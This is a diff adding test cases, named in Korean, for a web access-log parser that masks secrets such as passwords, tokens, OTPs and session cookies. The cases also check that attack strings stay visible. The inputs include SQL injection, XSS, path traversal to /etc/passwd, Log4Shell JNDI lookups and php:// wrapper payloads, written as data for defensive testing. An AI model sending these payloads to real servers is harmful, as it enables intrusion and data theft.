@@ -403,5 +403,678 @@
         }
       }
     }
+  },
+  {
+    "name": "nginx JSON, 경로($uri)와 쿼리($args)를 나눠 적은 로그",
+    "source": {
+      "log": "{\"remote_addr\":\"203.0.113.5\",\"request_method\":\"GET\",\"uri\":\"/item\",\"args\":\"id=1%27%20UNION%20SELECT%201&token=S3CRET\",\"status\":\"200\"}"
+    },
+    "expect": {
+      "method": "GET",
+      "path": "/item",
+      "query": "id=1%27%20UNION%20SELECT%201&token=***",
+      "query_norm": "id=1' union select 1&token=***",
+      "status": 200
+    }
+  },
+  {
+    "name": "nginx JSON, 쿼리까지 든 uri",
+    "source": {
+      "log": "{\"remote_addr\":\"203.0.113.5\",\"uri\":\"/item?y=1\",\"status\":200}"
+    },
+    "expect": {
+      "path": "/item",
+      "query": "y=1"
+    }
+  },
+  {
+    "name": "nginx JSON, 안에서 주소를 바꾼 요청은 들어온 주소를 쓴다",
+    "source": {
+      "log": "{\"request\":\"GET /credit-union-selection-guide HTTP/1.1\",\"uri\":\"/index.php\",\"args\":\"q=/credit-union-selection-guide\",\"status\":200}"
+    },
+    "expect": {
+      "path": "/credit-union-selection-guide",
+      "query": null
+    }
+  },
+  {
+    "name": "비밀값: 앞에 머리말이 붙은 JSON 줄(docker compose logs)",
+    "source": {
+      "log": "caddy-1  | {\"ts\":1798426801.52,\"request\":{\"remote_ip\":\"203.0.113.6\",\"uri\":\"/a?sid=S3CRET&b=1\",\"headers\":{\"Authorization\":[\"Bearer S3CRET\"],\"X-Api-Key\":[\"S3CRET\"],\"User-Agent\":[\"Go\"]}},\"status\":200}"
+    },
+    "expect": {
+      "event": {
+        "dataset": "web.unparsed"
+      },
+      "message": "caddy-1  | {\"ts\":1798426801.52,\"request\":{\"remote_ip\":\"203.0.113.6\",\"uri\":\"/a?sid=***&b=1\",\"headers\":{\"Authorization\":\"***\",\"X-Api-Key\":\"***\",\"User-Agent\":[\"Go\"]}},\"status\":200}"
+    }
+  },
+  {
+    "name": "비밀값: syslog 로 받은 JSON 줄",
+    "source": {
+      "log": "<190>Dec 28 10:00:01 web1 nginx: {\"http_authorization\":\"Bearer S3CRET\",\"http_cookie\":\"a=S3CRET; b=S3CRET\",\"request\":\"GET /a?pw=S3CRET HTTP/1.1\"}"
+    },
+    "expect": {
+      "message": "<190>Dec 28 10:00:01 web1 nginx: {\"http_authorization\":\"***\",\"http_cookie\":\"***\",\"request\":\"GET /a?pw=*** HTTP/1.1\"}"
+    }
+  },
+  {
+    "name": "비밀값: 본문에 든 JSON 의 숫자, 배열, 묶음과 콜론 앞 공백",
+    "source": {
+      "log": "{\"request_method\":\"POST\",\"request_uri\":\"/login\",\"status\":200,\"body\":\"{\\\"otp\\\":7351468,\\\"password\\\":[\\\"S3CRET\\\"],\\\"token\\\":{\\\"v\\\":\\\"S3CRET\\\"},\\\"pin\\\" : \\\"S3CRET\\\", \\\"secret\\\": 7351468\\n,\\\"page\\\":2,\\\"jwt\\\":null,\\\"passwd\\\":\\\"\\\"}\",\"password\" : \"S3CRET\"}"
+    },
+    "expect": {
+      "path": "/login",
+      "message": "{\"request_method\":\"POST\",\"request_uri\":\"/login\",\"status\":200,\"body\":\"{\\\"otp\\\":\\\"***\\\",\\\"password\\\":\\\"***\\\",\\\"token\\\":\\\"***\\\",\\\"pin\\\" : \\\"***\\\", \\\"secret\\\": \\\"***\\\"\\n,\\\"page\\\":2,\\\"jwt\\\":null,\\\"passwd\\\":\\\"\\\"}\",\"password\" : \"***\"}"
+    }
+  },
+  {
+    "name": "비밀값: 글자열 안의 글자열에 든 JSON",
+    "source": {
+      "log": "{\"request_uri\":\"/a\",\"event\":\"{\\\"body\\\":\\\"{\\\\\\\"password\\\\\\\":\\\\\\\"S3CRET\\\\\\\\\\\\\\\\\\\\\\\",\\\\\\\"otp\\\\\\\":7351468,\\\\\\\"note\\\\\\\":\\\\\\\"say \\\\\\\\\\\\\\\"hi\\\\\\\\\\\\\\\"\\\\\\\"}\\\"}\",\"status\":200}"
+    },
+    "expect": {
+      "message": "{\"request_uri\":\"/a\",\"event\":\"{\\\"body\\\":\\\"{\\\\\\\"password\\\\\\\":\\\\\\\"***\\\\\\\",\\\\\\\"otp\\\\\\\":\\\\\\\"***\\\\\\\",\\\\\\\"note\\\\\\\":\\\\\\\"say \\\\\\\\\\\\\\\"hi\\\\\\\\\\\\\\\"\\\\\\\"}\\\"}\",\"status\":200}"
+    }
+  },
+  {
+    "name": "값 안의 따옴표로 묶은 이름은 토큰 모양일 때만 가린다",
+    "source": {
+      "log": "{\"request_uri\":\"/a?q=\\\"token\\\":\\\"<script>alert(1)</script>\\\"&p={\\\"token\\\":\\\"S3CRETab12\\\"}&r={\\\"token\\\":\\\"<img src=x>\\\"}\",\"status\":200}"
+    },
+    "expect": {
+      "query": "q=\"token\":\"<script>alert(1)</script>\"&p={\"token\":\"***\"}&r={\"token\":\"<img src=x>\"}"
+    }
+  },
+  {
+    "name": "비밀값: / 를 \\/ 로 적는 JSON 의 사용자 이름과 비밀번호",
+    "source": {
+      "log": "{\"request_uri\":\"\\/a\",\"http_referer\":\"https:\\/\\/kim:S3CRET@r.example\\/b\",\"status\":200}"
+    },
+    "expect": {
+      "path": "/a",
+      "message": "{\"request_uri\":\"\\/a\",\"http_referer\":\"https:\\/\\/kim:***@r.example\\/b\",\"status\":200}"
+    }
+  },
+  {
+    "name": "비밀값: 대문자와 숫자로 이어 쓴 이름",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a?userPin=S3CRET&cardCvc=S3CRET&cvv2=S3CRET&userPwdConfirm=S3CRET&userPwChk=S3CRET&otpCode=S3CRET&sid2=S3CRET&session%5Fid=S3CRET&goodsCode=A1001234567&author=kim1234567&currentPage=2&spin=1&pinterest=x HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "query": "userPin=***&cardCvc=***&cvv2=***&userPwdConfirm=***&userPwChk=***&otpCode=***&sid2=***&session%5Fid=***&goodsCode=A1001234567&author=kim1234567&currentPage=2&spin=1&pinterest=x"
+    }
+  },
+  {
+    "name": "비밀값: JSON 필드 이름도 같은 기준",
+    "source": {
+      "log": "{\"request_uri\":\"/a\",\"status\":200,\"userPin\":\"S3CRET\",\"cardCvc\":7351468,\"goodsCode\":\"A1001234567\"}"
+    },
+    "expect": {
+      "message": "{\"request_uri\":\"/a\",\"status\":200,\"userPin\":\"***\",\"cardCvc\":\"***\",\"goodsCode\":\"A1001234567\"}"
+    }
+  },
+  {
+    "name": "경로에 끼운 token= 이 뒤의 공격을 숨기지 못한다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /token=S3CRET/../item?id=1%27%20union%20select%201 HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "path": "/token=***/../item",
+      "query": "id=1%27%20union%20select%201"
+    }
+  },
+  {
+    "name": "경로에 끼운 token= 이 뒤의 공격을 숨기지 못한다(/ 를 \\/ 로 적는 JSON)",
+    "source": {
+      "log": "{\"request_uri\":\"\\/token=S3CRET\\/..\\/.git\\/config\",\"status\":200}"
+    },
+    "expect": {
+      "path": "/token=***/../.git/config"
+    }
+  },
+  {
+    "name": "값 안에 심은 이름이 뒤의 공격을 숨기지 못한다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a?id=1+and+'token='token='+union+select+1&q=token=%3Cscript%3E&n=(pin=1)+union+select+2 HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "query": "id=1+and+'token='token='+union+select+1&q=token=%3Cscript%3E&n=(pin=***)+union+select+2"
+    }
+  },
+  {
+    "name": "비밀값: 값 안의 주소에 든 토큰",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /login?next=/x?token=S3CRET&tail=1 HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "query": "next=/x?token=***&tail=1"
+    }
+  },
+  {
+    "name": "상품 코드와 파일 이름 자리의 공격은 토큰으로 보지 않는다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /get?key=../../../../etc/passwd&file_key=/etc/passwd&code=1+union+select+null&ticket=..%2F..%2Fetc%2Fpasswd&image_key=img/2026/a.png HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "query": "key=../../../../etc/passwd&file_key=/etc/passwd&code=1+union+select+null&ticket=..%2F..%2Fetc%2Fpasswd&image_key=img/2026/a.png"
+    }
+  },
+  {
+    "name": "비밀값: 물음표 없이 적힌 쿼리의 값에 든 / 와 ;",
+    "source": {
+      "url": {
+        "path": "/a",
+        "query": "password=S3CRET/S3CRET;S3CRET&id=1"
+      },
+      "http": {
+        "response": {
+          "status_code": 200
+        }
+      }
+    },
+    "expect": {
+      "query": "password=***&id=1"
+    }
+  },
+  {
+    "name": "비밀값: = 를 \\u003d 로 적는 JSON",
+    "source": {
+      "log": "{\"request_uri\":\"/p?id\\u003d1\\u0026token\\u003dS3CRET\\u0026b\\u003d2\",\"status\":200}"
+    },
+    "expect": {
+      "query": "id=1&token=***&b=2"
+    }
+  },
+  {
+    "name": "출발지: 포트가 붙은 IPv4",
+    "source": {
+      "log": "{\"remote_addr\":\"203.0.113.5:52341\",\"request_uri\":\"/a\",\"status\":200}"
+    },
+    "expect": {
+      "source_ip": "203.0.113.5"
+    }
+  },
+  {
+    "name": "출발지: 포트가 붙은 IPv6",
+    "source": {
+      "log": "{\"remote_addr\":\"[2001:db8::1]:443\",\"request_uri\":\"/a\",\"status\":200}"
+    },
+    "expect": {
+      "source_ip": "2001:db8::1"
+    }
+  },
+  {
+    "name": "출발지: 포트가 붙은 host 는 서버의 주소라 쓰지 않는다",
+    "source": {
+      "log": "{\"host\":\"192.168.0.10:8080\",\"request_uri\":\"/a\",\"status\":200}"
+    },
+    "expect": {
+      "path": "/a",
+      "source_ip": null
+    }
+  },
+  {
+    "name": "출발지: 주소가 아닌 값",
+    "source": {
+      "log": "{\"remote_addr\":\"12:34\",\"request_uri\":\"/a\",\"status\":200}"
+    },
+    "expect": {
+      "path": "/a",
+      "source_ip": null
+    }
+  },
+  {
+    "name": "주소의 사용자:비밀번호@ 자리로 공격을 숨기지 못한다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a?id=x://a:'+or+1=1--@b&next=https://kim:S3CRET@h.example/a&u=x://a:%3Csvg@b HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "query": "id=x://a:'+or+1=1--@b&next=https://kim:***@h.example/a&u=x://a:%3Csvg@b"
+    }
+  },
+  {
+    "name": "; 뒤에 다른 매개변수가 오면 거기서 가리기를 멈춘다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a?token=S3CRET;id=1%27%20or%201=1&password=S3CRET;S3CRET&b=1 HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "query": "token=***;id=1%27%20or%201=1&password=***&b=1"
+    }
+  },
+  {
+    "name": "경로 조각에 든 공격은 비밀값으로 보지 않는다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /search/token=%3Cscript%3Ealert(1)/pin=<svg+onload=x>/session=S3CRET HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "path": "/search/token=%3Cscript%3Ealert(1)/pin=<svg+onload=x>/session=***"
+    }
+  },
+  {
+    "name": "User-Agent 에 심은 이름이 공격을 숨기지 못한다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a HTTP/1.1\" 200 5 \"-\" \"token=${jndi:ldap://203.0.113.5/a}\""
+    },
+    "expect": {
+      "user_agent": "token=${jndi:ldap://203.0.113.5/a}"
+    }
+  },
+  {
+    "name": "User-Agent 에 적은 JSON 이 공격을 숨기지 못한다",
+    "source": {
+      "log": "{\"request_uri\":\"/a?{\\\"token\\\":\\\"<script>\\\"}\",\"status\":200,\"headers\":{\"User-Agent\":[\"{\\\"token\\\":\\\"${jndi:ldap://203.0.113.5/a}\\\",\\\"pin\\\":\\\"S3CRET\\\"}\"],\"X\":[\"{\\\"token\\\":\\\"S3CRET <x>\\\"}\"]},\"http_user_agent\":\"{\\\"a\\\":\\\"{\\\\\\\"token\\\\\\\":\\\\\\\"${jndi:dns://x}\\\\\\\"}\\\"}\"}"
+    },
+    "expect": {
+      "query": "{\"token\":\"<script>\"}",
+      "user_agent": "{\"a\":\"{\\\"token\\\":\\\"${jndi:dns://x}\\\"}\"}"
+    }
+  },
+  {
+    "name": "비밀값: 필드로 나뉘어 온 로그의 본문과 원문",
+    "source": {
+      "url": {
+        "path": "/a",
+        "query": "p={\"token\":\"<script>\",\"pin\":\"S3CRET\"}"
+      },
+      "http": {
+        "response": {
+          "status_code": 200
+        },
+        "request": {
+          "body": {
+            "content": "{\"otp\":7351468,\"password\":\"S3CRET (1)\"}"
+          }
+        }
+      },
+      "event": {
+        "original": "caddy-1  | {\"uri\":\"/a?sid=S3CRET\",\"headers\":{\"Authorization\":[\"Bearer S3CRET\"]}}"
+      }
+    },
+    "expect": {
+      "query": "p={\"token\":\"<script>\",\"pin\":\"***\"}",
+      "original": {
+        "url": {
+          "path": "/a",
+          "query": "p={\"token\":\"<script>\",\"pin\":\"***\"}"
+        },
+        "http": {
+          "response": {
+            "status_code": 200
+          },
+          "request": {
+            "body": {
+              "content": "{\"otp\":\"***\",\"password\":\"***\"}"
+            }
+          }
+        },
+        "event": {
+          "original": "caddy-1  | {\"uri\":\"/a?sid=***\",\"headers\":{\"Authorization\":\"***\"}}"
+        }
+      }
+    }
+  },
+  {
+    "name": "비밀값: 본문에 든 주소의 사용자 이름과 비밀번호, 이름=값",
+    "source": {
+      "log": "{\"request_uri\":\"/a\",\"status\":200,\"body\":\"{\\\"url\\\":\\\"https://kim:S3CRET@r.example/b?sid=S3CRET\\\",\\\"note\\\":\\\"token=S3CRET\\\"}\"}"
+    },
+    "expect": {
+      "message": "{\"request_uri\":\"/a\",\"status\":200,\"body\":\"{\\\"url\\\":\\\"https://kim:***@r.example/b?sid=***\\\",\\\"note\\\":\\\"token=***\\\"}\"}"
+    }
+  },
+  {
+    "name": "나뉘어 온 주소(ECS 의 url.original)에 든 JSON 이 공격을 숨기지 못한다",
+    "source": {
+      "url": {
+        "original": "/search?q={\"token\":\"<script>alert(1)</script>\",\"pin\":\"S3CRET\"}"
+      },
+      "http": {
+        "request": {
+          "method": "GET"
+        },
+        "response": {
+          "status_code": 200
+        }
+      }
+    },
+    "expect": {
+      "path": "/search",
+      "query": "q={\"token\":\"<script>alert(1)</script>\",\"pin\":\"***\"}"
+    }
+  },
+  {
+    "name": "나뉘어 온 주소(nginx 의 request_uri)에 든 JSON 이 공격을 숨기지 못한다",
+    "source": {
+      "request_uri": "/search?q={\"token\":\"' or 1=1\"}",
+      "request_method": "GET",
+      "status": 200
+    },
+    "expect": {
+      "path": "/search",
+      "query": "q={\"token\":\"' or 1=1\"}"
+    }
+  },
+  {
+    "name": "나뉘어 온 주소(Traefik 의 RequestPath)에 든 JSON 이 공격을 숨기지 못한다",
+    "source": {
+      "RequestPath": "/search?q={\"token\":\"<script>alert(1)</script>\"}",
+      "RequestMethod": "GET",
+      "DownstreamStatus": 200
+    },
+    "expect": {
+      "path": "/search",
+      "query": "q={\"token\":\"<script>alert(1)</script>\"}"
+    }
+  },
+  {
+    "name": "점으로 이은 이름의 주소에 든 JSON 도 공격을 숨기지 못한다",
+    "source": {
+      "log": "{\"url.original\":\"/search?q={\\\"token\\\":\\\"<script>alert(1)</script>\\\"}\",\"http.response.status_code\":200}"
+    },
+    "expect": {
+      "path": "/search",
+      "query": "q={\"token\":\"<script>alert(1)</script>\"}"
+    }
+  },
+  {
+    "name": "비밀값: JSON 이 뒤에 오는 본문의 특수문자가 든 비밀번호",
+    "source": {
+      "log": "{\"request_uri\":\"/login\",\"status\":200,\"request_body\":\"data={\\\"userId\\\":\\\"kim\\\",\\\"userPw\\\":\\\"S3CRET*(1)\\\"}\"}"
+    },
+    "expect": {
+      "path": "/login",
+      "message": "{\"request_uri\":\"/login\",\"status\":200,\"request_body\":\"data={\\\"userId\\\":\\\"kim\\\",\\\"userPw\\\":\\\"***\\\"}\"}"
+    }
+  },
+  {
+    "name": "비밀값: 규칙이 읽지 않는 필드로 나뉘어 온 본문의 특수문자가 든 토큰",
+    "source": {
+      "request_uri": "/login",
+      "status": 200,
+      "request_body": "next=/cb?access_token=S3CRET+a/b==&x=1"
+    },
+    "expect": {
+      "original": {
+        "request_uri": "/login",
+        "status": 200,
+        "request_body": "next=/cb?access_token=***&x=1"
+      }
+    }
+  },
+  {
+    "name": "비밀값: 값 안의 주소에 인코딩해 든 토큰. 경로로 보이는 값은 그대로 둔다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /login?next=/cb?access_token=S3CRETa%2Bb%2Fc%3D%3D&f=token=1%2Fetc%2Fpasswd&x=1 HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "query": "next=/cb?access_token=***&f=token=1%2Fetc%2Fpasswd&x=1"
+    }
+  },
+  {
+    "name": "비밀값: nginx 가 한 줄 로그 끝에 \\x22 로 적은 본문",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"POST /login HTTP/1.1\" 200 5 \"-\" \"curl/8\" \"{\\x22userId\\x22:\\x22kim\\x22,\\x22userPw\\x22:\\x22S3CRET12\\x22}\""
+    },
+    "expect": {
+      "path": "/login",
+      "message": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"POST /login HTTP/1.1\" 200 5 \"-\" \"curl/8\" \"{\\x22userId\\x22:\\x22kim\\x22,\\x22userPw\\x22:\\x22***\\x22}\""
+    }
+  },
+  {
+    "name": "비밀값: escape=json 없이 만든 nginx JSON 로그의 본문",
+    "source": {
+      "log": "{\"request_uri\":\"/login\",\"status\":200,\"request_body\":\"{\\x22userId\\x22:\\x22kim\\x22,\\x22userPw\\x22:\\x22S3CRET*(1)\\x22}\"}"
+    },
+    "expect": {
+      "event": {
+        "dataset": "web.unparsed"
+      },
+      "message": "{\"request_uri\":\"/login\",\"status\":200,\"request_body\":\"{\\x22userId\\x22:\\x22kim\\x22,\\x22userPw\\x22:\\x22***\\x22}\"}"
+    }
+  },
+  {
+    "name": "비밀값: 따옴표를 \\u0022 로 적는 .NET 로그의 본문",
+    "source": {
+      "log": "{\"request_uri\":\"/login?q=%5Cu0022java\",\"status\":200,\"body\":\"{\\u0022userId\\u0022:\\u0022kim\\u0022,\\u0022userPw\\u0022:\\u0022S3CRET*(1)\\u0022}\"}"
+    },
+    "expect": {
+      "path": "/login",
+      "query_norm": "q=\\u0022java",
+      "message": "{\"request_uri\":\"/login?q=%5Cu0022java\",\"status\":200,\"body\":\"{\\u0022userId\\u0022:\\u0022kim\\u0022,\\u0022userPw\\u0022:\\u0022***\\u0022}\"}"
+    }
+  },
+  {
+    "name": "따옴표를 \\x22 로 적은 주소의 JSON 이 공격을 숨기지 못한다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /search?q={\\x22token\\x22:\\x22%3Cscript%3E\\x22,\\x22pin\\x22:\\x22S3CRET\\x22} HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "query": "q={%22token%22:%22%3Cscript%3E%22,%22pin%22:%22***%22}"
+    }
+  },
+  {
+    "name": "비밀값: 줄여 쓴 비밀번호 이름",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a?pswd=S3CRET*(1)&userPswd=S3CRET*(1)&lgnPswd=S3CRET*(1)&passConfirm=S3CRET*(1)&userpwchk=S3CRET*(1)&hMac=S3CRET*(1)&groupsWd=1&cropW=20 HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "query": "pswd=***&userPswd=***&lgnPswd=***&passConfirm=***&userpwchk=***&hMac=***&groupsWd=1&cropW=20"
+    }
+  },
+  {
+    "name": "비밀값: 번호나 토큰만 들어가는 이름",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a?rrn=S3CRET-1&rrno=S3CRET-1&certNo=S3CRET-1&cert_num=S3CRET-1&authNo=S3CRET-1&pinCode=S3CRET-1&PINCODE=S3CRET-1&pinNo=S3CRET-1&otpnum=S3CRET-1&smsCode=S3CRET-1&crdNo=S3CRET-1&userPin=S3CRET-1&sid=S3CRET-1&sid2=S3CRET-1&concertNo=12&currNo=3&newsid=20&classId=7 HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "query": "rrn=***&rrno=***&certNo=***&cert_num=***&authNo=***&pinCode=***&PINCODE=***&pinNo=***&otpnum=***&smsCode=***&crdNo=***&userPin=***&sid=***&sid2=***&concertNo=12&currNo=3&newsid=20&classId=7"
+    }
+  },
+  {
+    "name": "비밀값: 대문자로 이어 쓴 key 의 토큰",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a?serviceKey=S3CRETab12345678&service_key=S3CRETab12345678&appKey=S3CRETab12345678&confmKey=S3CRETab12345678&licenseKey=S3CRETab12345678&remember-me=S3CRETab12345678&sortKey=price&error_code=INVALID_REQUEST HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "query": "serviceKey=***&service_key=***&appKey=***&confmKey=***&licenseKey=***&remember-me=***&sortKey=price&error_code=INVALID_REQUEST"
+    }
+  },
+  {
+    "name": "번호가 들어가는 이름과 sid 로 끝나는 이름의 공격은 그대로 둔다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a?newsid=1%27%20union%20select%201,2&contentsid=1%27%20union%20select%201,2&sid1=1%27%20union%20select%201,2&sid=1%27%20union%20select%201,2&certNo=1%27%20union%20select%201,2&userPin=1%27%20union%20select%201,2 HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "query": "newsid=1%27%20union%20select%201,2&contentsid=1%27%20union%20select%201,2&sid1=1%27%20union%20select%201,2&sid=1%27%20union%20select%201,2&certNo=1%27%20union%20select%201,2&userPin=1%27%20union%20select%201,2"
+    }
+  },
+  {
+    "name": "비밀값의 이름에 넣은 인코딩한 ${ 는 가리지 않는다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a?token=%24%7Bjndi:ldap://203.0.113.5/a%7D&password=$%7Bjndi:dns://x%7D&userPw=%2524%257Bjndi:dns://x%257D&apiKey=%25%32%34%7Bjndi:dns://x%7D HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "query": "token=%24%7Bjndi:ldap://203.0.113.5/a%7D&password=$%7Bjndi:dns://x%7D&userPw=%2524%257Bjndi:dns://x%257D&apiKey=%25%32%34%7Bjndi:dns://x%7D",
+      "query_norm": "token=${jndi:ldap://203.0.113.5/a}&password=${jndi:dns://x}&userpw=${jndi:dns://x}&apikey=${jndi:dns://x}"
+    }
+  },
+  {
+    "name": "비밀값: JSON 필드 code·key·ticket 의 토큰",
+    "source": {
+      "log": "{\"request_uri\":\"/cb\",\"status\":200,\"ticket\":\"ST-1-S3CRETab12\",\"error_code\":\"INVALID_REQUEST\",\"body\":\"{\\\"code\\\":\\\"4/0AS3CRETx-y_z12\\\",\\\"key\\\":\\\"price\\\",\\\"goodsCode\\\":\\\"A1001234567\\\"}\"}"
+    },
+    "expect": {
+      "message": "{\"request_uri\":\"/cb\",\"status\":200,\"ticket\":\"***\",\"error_code\":\"INVALID_REQUEST\",\"body\":\"{\\\"code\\\":\\\"***\\\",\\\"key\\\":\\\"price\\\",\\\"goodsCode\\\":\\\"A1001234567\\\"}\"}"
+    }
+  },
+  {
+    "name": "비밀값: 나뉘어 온 필드의 code·key·ticket 과 번호",
+    "source": {
+      "request_uri": "/cb",
+      "status": 200,
+      "ticket": "ST-1-S3CRETab12",
+      "certNo": "S3CRET",
+      "sortKey": "price"
+    },
+    "expect": {
+      "original": {
+        "request_uri": "/cb",
+        "status": 200,
+        "ticket": "***",
+        "certNo": "***",
+        "sortKey": "price"
+      }
+    }
+  },
+  {
+    "name": "비밀값: 매개변수에 인코딩해 넣은 JSON. 공격 구문은 그대로 둔다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a?param=%7B%22userId%22%3A%22kim%22%2C%22userPw%22%3A%22S3CRET12%22%2C%22certNo%22%3A%20123456%2C%22token%22%3A%22%3Cscript%3E%22%7D&b=1 HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "query": "param=%7B%22userId%22%3A%22kim%22%2C%22userPw%22%3A%22***%22%2C%22certNo%22%3A%20***%2C%22token%22%3A%22%3Cscript%3E%22%7D&b=1"
+    }
+  },
+  {
+    "name": "비밀값의 이름 뒤에 온 php:// 는 그대로 둔다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a?q=token=php://filter/x&sid=php://input&w=pin=file%3A//x HTTP/1.1\" 200 5 \"-\" \"curl/8\""
+    },
+    "expect": {
+      "query": "q=token=php://filter/x&sid=php://input&w=pin=file%3A//x"
+    }
+  },
+  {
+    "name": "비밀값: 한 줄 로그에서 요청 뒤에 온 참조 주소, 본문, 쿠키의 특수문자가 든 값",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"POST /login?q={\\x22token\\x22:\\x22%3Cscript%3E\\x22} HTTP/1.1\" 200 5 \"https://r.example/?x=1#access_token=S3CRET+a/b==\" \"token=${jndi:dns://x}\" \"{\\x22userPw\\x22:\\x22S3CRET*(1)\\x22}\" \"a=1;token=S3CRET*(1);b=2\""
+    },
+    "expect": {
+      "path": "/login",
+      "query": "q={%22token%22:%22%3Cscript%3E%22}",
+      "user_agent": "token=${jndi:dns://x}",
+      "message": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"POST /login?q={\\x22token\\x22:\\x22%3Cscript%3E\\x22} HTTP/1.1\" 200 5 \"https://r.example/?x=1#access_token=***\" \"token=${jndi:dns://x}\" \"{\\x22userPw\\x22:\\x22***\\x22}\" \"a=1;token=***;b=2\""
+    }
+  },
+  {
+    "name": "쿼리 맨 앞의 사용자:비밀번호@ 자리로도 공격을 숨기지 못한다. 참조 주소의 비밀번호는 모두 가린다",
+    "source": {
+      "log": "{\"uri\":\"/p.php\",\"args\":\"http://a:<svg+onload=alert(1)>@b\",\"http_referer\":\"https://kim:S3CRET(1)@r.example/\",\"refs\":[\"https://kim:S3CRET(1)@r.example/\"],\"status\":200}"
+    },
+    "expect": {
+      "path": "/p.php",
+      "query": "http://a:<svg+onload=alert(1)>@b",
+      "message": "{\"uri\":\"/p.php\",\"args\":\"http://a:<svg+onload=alert(1)>@b\",\"http_referer\":\"https://kim:***@r.example/\",\"refs\":[\"https://kim:***@r.example/\"],\"status\":200}"
+    }
+  },
+  {
+    "name": "나뉘어 온 쿼리 맨 앞의 사용자:비밀번호@ 자리로도 공격을 숨기지 못한다",
+    "source": {
+      "url": {
+        "path": "/p.php",
+        "query": "http://a:<svg+onload=alert(1)>@b"
+      },
+      "http": {
+        "request": {
+          "referrer": "https://kim:S3CRET(1)@r.example/"
+        },
+        "response": {
+          "status_code": 200
+        }
+      }
+    },
+    "expect": {
+      "path": "/p.php",
+      "query": "http://a:<svg+onload=alert(1)>@b"
+    }
+  },
+  {
+    "name": "요청 줄의 전체 주소에 든 비밀번호는 가리고 공격은 그대로 둔다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET http://kim:S3CRET!1@h.example/a?u=http://a:<svg>@b HTTP/1.1\" 200 5 \"-\" \"x\""
+    },
+    "expect": {
+      "path": "/a",
+      "query": "u=http://a:<svg>@b",
+      "message": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET http://kim:***@h.example/a?u=http://a:<svg>@b HTTP/1.1\" 200 5 \"-\" \"x\""
+    }
+  },
+  {
+    "name": "비밀값: 한 줄 로그에서 요청 뒤에 온 번호 이름의 특수문자가 든 값(Express 세션 쿠키). 요청 주소의 공격은 그대로 둔다",
+    "source": {
+      "log": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a?sid=1%27%20union%20select%201 HTTP/1.1\" 200 5 \"https://r.example/cb?sid=S3CRET%2F%2B&x=1\" \"curl/8\" \"theme=dark; connect.sid=s%3AS3CRET.Lm%2B12%2FabCD\""
+    },
+    "expect": {
+      "query": "sid=1%27%20union%20select%201",
+      "message": "203.0.113.9 - - [28/Dec/2026:10:00:01 +0900] \"GET /a?sid=1%27%20union%20select%201 HTTP/1.1\" 200 5 \"https://r.example/cb?sid=***&x=1\" \"curl/8\" \"theme=dark; connect.sid=***\""
+    }
+  },
+  {
+    "name": "비밀값: 규칙이 읽지 않는 본문과 필드에 든 번호 이름의 특수문자가 든 값",
+    "source": {
+      "log": "{\"request_uri\":\"/a?q={\\\"sid\\\":\\\"1' union select 1\\\"}\",\"status\":200,\"sid\":\"s:S3CRET.Lm+12/ab\",\"request_body\":\"{\\\"sid\\\":\\\"s:S3CRET.Lm+12/ab\\\",\\\"pin\\\":\\\"S3CRET (1)\\\"}\"}"
+    },
